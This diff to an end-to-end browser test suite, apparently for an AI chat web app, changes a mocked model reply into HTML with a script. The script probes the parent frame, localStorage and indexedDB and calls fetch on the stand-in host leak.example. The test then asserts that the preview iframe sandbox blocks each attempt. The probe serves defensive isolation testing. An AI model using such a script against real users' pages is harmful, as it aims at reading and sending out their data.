@@ -37,7 +37,7 @@ def mock(route):
   mode=stub['type']
   if mode=='empty':return route.fulfill(json={'choices':[]},headers=h)
   if mode=='429':return route.fulfill(status=429,headers=h,body='busy')
-  if mode=='html':return route.fulfill(json={'choices':[{'message':{'content':'```html\n<main><h1>My design</h1><script>document.body.innerHTML="oops"</script></main>\n```'}}]},headers=h)
+  if mode=='html':return route.fulfill(json={'choices':[{'message':{'content':'```html\n<main><h1>My design</h1><script>const r=[];for(const f of [()=>parent.document.title,()=>top.localStorage.length,()=>indexedDB.open("x")])try{f();r.push("OPEN")}catch(e){r.push(e.name)}fetch("https://leak.example/").then(()=>r.push("SENT"),()=>r.push("offline")).then(()=>document.querySelector("h1").textContent+=": "+r.join())</script></main>\n```'}}]},headers=h)
   if mode=='text':return route.fulfill(headers=h,content_type='text/event-stream',body='data: {"choices":[{"delta":{"content":"Hey "}}]}\n\ndata: {"choices":[{"delta":{"content":"Alex!"}}]}')
  if req.url.startswith("https://r.jina.ai/https://freeserp.ai/"):
   if stub['type']=='wiki':return route.fulfill(status=401,headers=h)
@@ -95,7 +95,10 @@ try:
  with zipfile.ZipFile(dl.value.path()) as z:
   assert z.testzip()==None and b'My design' in z.read('index.html') and b'open index.html' in z.read('README.txt')
  test("project ZIP code and guide")
- C('.preview-btn');expect(g.frame_locator('#previewFrame').locator('h1')).to_have_text('My design');C('#previewClose');test('sandboxed visual preview')
+ # The page's script runs, and each attempt to leave its frame fails.
+ C('.preview-btn');expect(g.frame_locator('#previewFrame').locator('h1')).to_have_text('My design: SecurityError,SecurityError,SecurityError,offline')
+ assert sorted(L('#previewFrame').get_attribute('sandbox').split())==['allow-forms','allow-scripts'] and not any('leak.example' in r[0] for r in requests)
+ C('#previewClose');test('isolated live preview')
  stub['type']='429';send('please try');assert 'rate-limiting' in last();test('rate limit handled')
  stub['type']='empty';send('try empty');assert 'empty reply' in last();test('empty response handled')
  stub['type']='text';num=L('.chat-item').count();L('[data-act=regen]').first.click();L('#sendBtn').wait_for();assert L('.chat-item').count()==num+1 and L('.msg').count()==2;test('retry forks earlier messages')
